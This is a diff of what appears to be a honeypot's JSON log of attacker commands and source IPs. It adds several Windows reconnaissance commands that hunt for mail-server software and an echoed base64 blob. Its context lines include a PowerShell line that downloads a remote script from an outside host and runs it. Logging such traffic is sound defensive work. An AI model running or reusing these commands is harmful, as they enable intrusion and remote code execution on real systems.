@@ -4613,7 +4613,7 @@
     {
       "command": "%windir%\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -NoP -C \"try{[Net.ServicePointManager]::SecurityProtocol=3072}catch{};function D($p){$r=[Net.WebRequest]::Create($p);$r.UserAgent='Mozilla/5.0';$r.Proxy=$null;$r.AutomaticDecompression=3;(New-Object IO.StreamReader($r.GetResponse().GetResponseStream())).ReadToEnd()};$t=D('https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1');\u0026 ([scriptblock]::Create($t)) c05 v4.showopenai.com 443 \u003choneypot\u003e_443 https://sync.showopenai.com \u003choneypot\u003e:443",
       "category": "download",
-      "times_seen": 199,
+      "times_seen": 203,
       "distinct_sources": 1,
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-25",
@@ -54795,6 +54795,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "(hostname \u0026 tasklist /svc | findstr /i \"smtp mail\") \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END-d2c7aa06b3e449a0b3fde4390d4a316f\u003e\u003e%TEMP%\\o",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-25",
+      "last_seen": "2026-12-25",
+      "answered_by": "canned"
+    },
+    {
       "command": "(hostname \u0026 whoami \u0026 wmic computersystem get Name,Domain,Manufacturer,Model,PartOfDomain /value 2\u003enul \u0026 net config workstation \u0026 reg query \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\" /v ProductName \u0026 reg query \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\" /v CurrentBuild) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END-16b0d4363a8746f6a20dad9a76e2f37c\u003e\u003e%TEMP%\\o",
       "category": "discovery",
       "times_seen": 1,
@@ -55092,12 +55101,30 @@
       "answered_by": "canned"
     },
     {
+      "command": "(tasklist /svc \u0026 echo ===NET=== \u0026 netstat -ano -p tcp | findstr LISTENING \u0026 echo ===SVC=== \u0026 sc query SMTPSVC \u0026 echo ===REG=== \u0026 (reg query \"HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Uninstall\" /s /v DisplayName \u0026 reg query \"HKLM\\SOFTWARE\\WOW6432Node\\Microsoft\\Windows\\CurrentVersion\\Uninstall\" /s /v DisplayName) | findstr /i \"DisplayName\" | findstr /i \"Mail hMail MDaemon Exchange Smarter Kerio IceWarp SMTP Mercury WinMail Dovecot Postfix Surge GFI\") \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-25",
+      "last_seen": "2026-12-25",
+      "answered_by": "canned"
+    },
+    {
       "command": "(tasklist /svc \u0026 net start) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END-947c60dc5aa4448695ea5ab17c50d719\u003e\u003e%TEMP%\\o",
       "category": "discovery",
       "times_seen": 1,
       "distinct_sources": 1,
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-23",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(tasklist | findstr /i \"smoke\") \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END-cdfd1577d9ca43ecb11cbec31015b5b8\u003e\u003e%TEMP%\\o",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-25",
+      "last_seen": "2026-12-25",
       "answered_by": "canned"
     },
     {
@@ -57362,6 +57389,15 @@
     {
       "command": "echo 9gcACg7UBgYALu8GBgAuCgcGAC4lBwYAVk4HBgAqAAByAqwANAJsBB0CAiYEugImBMIG4Ag0BuAIgAakCjQGjgqABpAEHAJ6AAABBgIABjICUAEGAgAGMgJQAQYCAAYyAlABBgIABjICUAEGAgAGMgJQGSQDABIBPgALcAAAlAUDAPT2BwDiAQAAKP32BwAm9wcAEA53BwYALpIHBgAurQcGAC7IBwYAfsgHBgDOyAcGAP7IBwYALuMHBgAUAACeAlAEUgY0ChwMHA6EEDoO0QMAAQYCAAYyAlABBgIABjICUAEGAgAGMgJQAQYCAAYyAlABBgIABjICUBkkAwASATwAC3AAAJQFAwB89wcA0gEAACiF9wcAqfcHAA4O/gcGAC4ZCAYAXhkIBgAuNAgGAC5PCAYAfk8IBgAuaggGABYAALgCNgZSACYGVgg0DMgOLAwBBAYcAAAAAAEGAgAGMgJQAQYCAAYyAlABBgIABjICUAEGAgAGMgJQAQYCAAYyAlAZHgIADAEhAJQFAwAA+AcA+gAAACgJ+AcAHvgHAAgOhQgGAC6gCAYALrsIBgAu1ggGABwAAHYCRgAsAiwEOAIcACwEFQMGUggmBhwEeAIcAAEGAgAGMgJQAQYCAAYyAlABBgIABjICUAEGAgAGMgJQGSUDABMBuAIGcAAAlAUDAHT4BwCyFQAAKH34BwAE+QcANA7xCAYALgwJBgAuJwkGAFZCCQYALl0JBgAueAkGAH54CQYA9ngJBgAukwk",
       "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-25",
+      "last_seen": "2026-12-25",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo ===PROC=== \u0026 tasklist /svc \u0026 echo ===NET=== \u0026 netstat -ano -p tcp | findstr LISTENING \u0026 echo ===SVC=== \u0026 sc query type= service state= all | findstr /i SERVICE_NAME \u0026 echo ===REG=== \u0026 (reg query \"HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Uninstall\" /s /v DisplayName \u0026 reg query \"HKLM\\SOFTWARE\\WOW6432Node\\Microsoft\\Windows\\CurrentVersion\\Uninstall\" /s /v DisplayName) | findstr /i \"DisplayName\" | findstr /i \"mail hmail mdemon mdaemon exchange smarter kerio icewarp smtp mercury winmail dovecot postfix surge communigate spamtitan mailarchiva\" \u0026 echo",
+      "category": "discovery",
       "times_seen": 1,
       "distinct_sources": 1,
       "first_seen": "2026-12-25",
@@ -68701,7 +68737,7 @@
       "ip": "128.14.224.248",
       "first_seen": "2026-12-19",
       "last_seen": "2026-12-25",
-      "requests": 6867,
+      "requests": 6951,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
@@ -69268,7 +69304,7 @@
       "ip": "156.198.235.40",
       "first_seen": "2026-12-25",
       "last_seen": "2026-12-25",
-      "requests": 1792,
+      "requests": 1990,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36"
@@ -70086,7 +70122,7 @@
       "ip": "188.191.144.64",
       "first_seen": "2026-12-19",
       "last_seen": "2026-12-25",
-      "requests": 433,
+      "requests": 439,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0",
@@ -73848,8 +73884,8 @@
     {
       "ip": "92.255.57.7",
       "first_seen": "2026-12-23",
-      "last_seen": "2026-12-24",
-      "requests": 90,
+      "last_seen": "2026-12-25",
+      "requests": 108,
       "kind": "exploit",
       "user_agents": [
         "nemesiis-cve-2026-142748-poc"
